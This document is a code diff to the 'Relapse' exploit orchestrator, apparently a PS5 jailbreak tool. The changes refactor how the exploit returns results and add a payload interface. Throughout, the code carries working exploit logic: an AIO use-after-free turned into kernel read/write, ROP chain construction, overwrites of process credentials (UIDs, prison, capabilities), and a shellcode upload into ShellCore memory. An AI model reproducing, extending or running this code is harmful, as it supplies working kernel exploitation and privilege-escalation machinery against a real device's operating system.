@@ -55,6 +55,7 @@ def _segment_valid_for_kstuff(addr, size):
 
 
 def _recv_exact(conn, n, timeout=45):
+    import socket as _sock
     conn.settimeout(timeout)
     buf = b''
     while len(buf) < n:
@@ -62,6 +63,10 @@ def _recv_exact(conn, n, timeout=45):
         if not chunk:
             break
         buf += chunk
+        try:
+            conn.setsockopt(_sock.IPPROTO_TCP, 12, 1)  # TCP_QUICKACK
+        except OSError:
+            pass
     return buf
 
 
@@ -268,6 +273,8 @@ class RelapseOrchestrator(RelapseStageMixin):
     # ═══════════════════════════════════════════════════════════════
 
     def run(self, diag=False, smoketest=False):
+        """Run the relapse exploit. Returns (success, msg).
+        Does NOT send a finalization chain — the caller handles that."""
         self.diag = diag
         print(f'\n{"="*64}')
         print(f'  RELAPSE: AIO multi-wait mode-0 UAF → kernel R/W')
@@ -284,11 +291,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         except Exception as e:
             print(f'\n[-] Exploit error: {e}')
             import traceback; traceback.print_exc()
-            try:
-                self._send_chain(self.stage_done('CLEANUP', halt=True))
-            except Exception:
-                pass
-            return False
+            return False, 'CLEANUP'
 
     def _run_exploit(self):
         conn = self.conn
@@ -351,8 +354,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         _phase('setup_batches')
 
         if len(all_ids) < waiter_count:
-            self._send_chain(self.stage_done('SETUP FAIL', halt=True))
-            return False
+            return False, 'SETUP FAIL'
 
         group_count = min(len(all_ids), waiter_count)
         group_ids = bytearray(group_count * 4)
@@ -375,8 +377,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             ro['oid_a']['deadSink'], ro['oid_a']['kindByte3'],
             'kern.smp.cpus')
         if not success:
-            self._send_chain(self.stage_done('ARM A FAIL', halt=True))
-            return False
+            return False, 'ARM A FAIL'
         print(f'[+] OID A armed (kern.smp.cpus writable)')
         _phase('arm_a')
 
@@ -387,8 +388,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             bytes(struct.pack('<' + 'I' * steer_count, *steer_ids)),
             steer_count)
         if not steer_ok:
-            self._send_chain(self.stage_done('STEER FAIL', halt=True))
-            return False
+            return False, 'STEER FAIL'
         print(f'[+] OID A steered → writes to OID B arg1')
         _phase('steer')
 
@@ -401,8 +401,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             ro['oid_a']['deadSink'], ro['oid_b']['kindByte3'],
             'kern.smp.maxcpus')
         if not success_b:
-            self._send_chain(self.stage_done('ARM B FAIL', halt=True))
-            return False
+            return False, 'ARM B FAIL'
         print(f'[+] OID B armed (kern.smp.maxcpus writable)')
         _phase('arm_b')
 
@@ -527,8 +526,7 @@ class RelapseOrchestrator(RelapseStageMixin):
             proc = next_proc
 
         if not found_proc:
-            self._send_chain(self.stage_done('PROC NOT FOUND', halt=True))
-            return False
+            return False, 'PROC NOT FOUND'
         print(f'[+] Found proc at 0x{found_proc:x} ({hop+1} hops)')
 
         fields = kread64_batch([
@@ -578,9 +576,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         if not _segment_valid_for_kstuff(orig_seg_addr, orig_seg_size):
             print('[!] ShellCore segment0 is already invalid for kstuff; '
                   'reboot PS5 before another attempt.')
-            self._send_chain(self.stage_done('INVALID STOCK SHELLCORE SEGMENT',
-                                             halt=True))
-            return False
+            return False, 'INVALID STOCK SHELLCORE SEGMENT'
 
         # Batch 1: all ucred writes (UIDs + prison + caps + attrs)
         ucred_writes = [
@@ -653,15 +649,13 @@ class RelapseOrchestrator(RelapseStageMixin):
         self._send_chain(chain)
         sc_fd = struct.unpack_from('<q', _recv_exact(conn, 8), 0)[0]
         if sc_fd < 0:
-            self._send_chain(self.stage_done('POST_ESC JITSHM FAIL', halt=True))
-            return False
+            return False, 'POST_ESC JITSHM FAIL'
 
         chain = self.stage_mmap_fd(sc_pages, sc_fd)
         self._send_chain(chain)
         sc_base = _u64(_recv_exact(conn, 8))
         if sc_base == 0 or sc_base == 0xFFFFFFFFFFFFFFFF:
-            self._send_chain(self.stage_done('POST_ESC MMAP FAIL', halt=True))
-            return False
+            return False, 'POST_ESC MMAP FAIL'
 
         # Send shellcode binary
         chain = self.stage_recv_into(sc_base, (len(post_esc_bin) + 0xF) & ~0xF)
@@ -806,8 +800,7 @@ class RelapseOrchestrator(RelapseStageMixin):
         print(f'  elfldr rv={sc_elfldr_rv}, status={sc_status}')
         _phase('mega_shellcode')
         if sc_status != 0:
-            self._send_chain(self.stage_done(f'MEGA SHELLCODE FAIL status={sc_status}', halt=True))
-            return False
+            return False, f'MEGA SHELLCODE FAIL status={sc_status}'
 
         # mega3 has returned with its sysctl OIDs restored. Its crossed pipe
         # pair remains open, so restore the ShellCore bounds before finishing.
@@ -848,20 +841,9 @@ class RelapseOrchestrator(RelapseStageMixin):
               f'addr=0x{after_addr:x} size=0x{after_size:x}')
         if repair_status != 0 or after_addr != orig_seg_addr or \
                 after_size != orig_seg_size:
-            self._send_chain(self.stage_done('SHELLCORE SEGMENT RESTORE FAILED',
-                                             halt=True))
-            return False
+            return False, 'SHELLCORE SEGMENT RESTORE FAILED'
 
-        self._send_chain(self.stage_done(f'JAILBREAK OK kbase=0x{self.kbase:x}', halt=False))
-        ack = _recv_exact(conn, 4, timeout=10)
-        if ack == b'DONE':
-            print(f'  [+] PS5 acknowledged thread exit')
-        conn.close()
-        print(f'\n{"="*64}')
-        print(f'  RELAPSE: DONE — DHCPv6 thread exited, TCP closed')
-        print(f'  elfldr payload server should be on port 9021')
-        print(f'{"="*64}')
-        return True
+        return True, f'JAILBREAK OK kbase=0x{self.kbase:x}'
 
     # ── Diagnostics ──
 
@@ -874,11 +856,9 @@ class RelapseOrchestrator(RelapseStageMixin):
             data = _recv_exact(self.conn, 8, timeout=15)
             if len(data) < 8:
                 print(f'FAIL')
-                self._send_chain(self.stage_done(f'DIAG FAIL: {test}', halt=True))
-                return False
+                return False, f'DIAG FAIL: {test}'
             print(f'OK  0x{_u32(data,0):08x} 0x{_u32(data,4):08x}')
-        self._send_chain(self.stage_done('DIAG ALL OK', halt=True))
-        return True
+        return True, 'DIAG ALL OK'
 
     # ── UAF helpers ──
 
@@ -1055,65 +1035,26 @@ class RelapseOrchestrator(RelapseStageMixin):
         return False
 
 
-def bootstrap_dump_regions(N, fw, buf_data_off=None):
-    """Post-GOT-leak libSceNet state to stream over TCP for diagnostics."""
-    sn = fw.sn
-    bdo = buf_data_off if buf_data_off is not None else sn['buf_recv']
-    return [
-        ('conn_fd_pool', N + bdo + 0x1000, 0x10),
-        ('conn_fd_safe', N + N_OFF_CONN_FD,            0x10),
-        ('buf_hdr',      N + sn['buf_hdr'],            0x40),
-        ('data_start',   N + sn['data_start'],         0x20),
-        ('timer_mgr',    N + sn['timer_mgr'],          0x40),
-        ('session_head', N + sn['session_head'],        0x40),
-    ]
 
-
-def build_chain_relapse(N, LC, LK_base, base, kernel_base, ko,
-                        fw=None, diag=False, buf_data_off=None):
-    """Bootstrap chain: echo test + reload_loop into CHAIN_B."""
-    r = Rop(N, LC, LK_base, base, fw=fw)
-    sn = r.fw.sn
-    buf_off = buf_data_off if buf_data_off is not None else sn['buf_recv']
-    BUF = N + buf_off
+def payload_setup(N, buf_off, fw, diag, **kw):
+    """Relapse payload interface for exploit.py.
+    Returns (build_cb, run_fn)."""
     CHAIN_B = N + buf_off + 0x41E90
-    RELOAD_SIZE = _RELOAD_SIZE
-    CONN_FD_LOC = N + N_OFF_CONN_FD
-    POOL_FD_LOC = BUF + 0x1000
-    r.conn_fd_loc = CONN_FD_LOC
 
-    mp_slot = r.pos() + 8
-    r.pop_rdi(0); r.pop_rsi(0); r.call_lk('pipe2')
-    r.repair_net_state()
+    def build_cb(r):
+        r.reload_loop(CHAIN_B, size=_RELOAD_SIZE, conn_fd_loc=r.conn_fd_loc)
 
-    # Copy the accepted TCP fd from the pool location (where stage3
-    # stored it) to a safe slot outside libSceNet's allocator pool,
-    # so DHCPv6 receive processing cannot clobber it.
-    r.align()
-    r.set_args(CONN_FD_LOC, POOL_FD_LOC, 8)
-    r.call_n(sn['plt_memcpy'])
+    def run_fn(conn, N, LC, LK, kernel_base, fw, ko, **kw):
+        orch = RelapseOrchestrator(conn, N, LC, LK, kernel_base, fw, ko, **kw)
+        success, msg = orch.run(diag=diag)
 
-    if diag:
-        r.notif_tcp_later(b'B:ALIVE!')
+        def send_done(done_msg):
+            from exploit import _build_done_chain
+            chain = _build_done_chain(orch, done_msg)
+            orch._send_chain(chain)
+            ack = _recv_exact(conn, 4, timeout=10)
+            return ack == b'DONE'
 
-    r.nop()
-    m0 = r.pos() + 8
-    r.pop_rdi(0); r.call_n(sn['sendnotif'])
+        return success, msg, send_done
 
-    buf_slot = r.tcp_send(8)
-
-    if diag:
-        for name, addr, size in bootstrap_dump_regions(N, fw=fw, buf_data_off=buf_off):
-            r.tcp_send_addr(addr, size)
-
-    r.reload_loop(CHAIN_B, size=RELOAD_SIZE, conn_fd_loc=CONN_FD_LOC)
-
-    echo = r.place(struct.pack('<II', 0xDEADBEEF, 0xCAFEF00D))
-    r.place(b'\x00' * 1400)
-    mp = r.place(b'\x00' * 8)
-    s0 = r.place(b'RELAPSE BOOT\x00')
-
-    r.set(mp_slot, r.addr(mp))
-    r.set(m0, r.addr(s0))
-    r.set(buf_slot, r.addr(echo))
-    return r.build(auto_ending=False)
+    return build_cb, run_fn
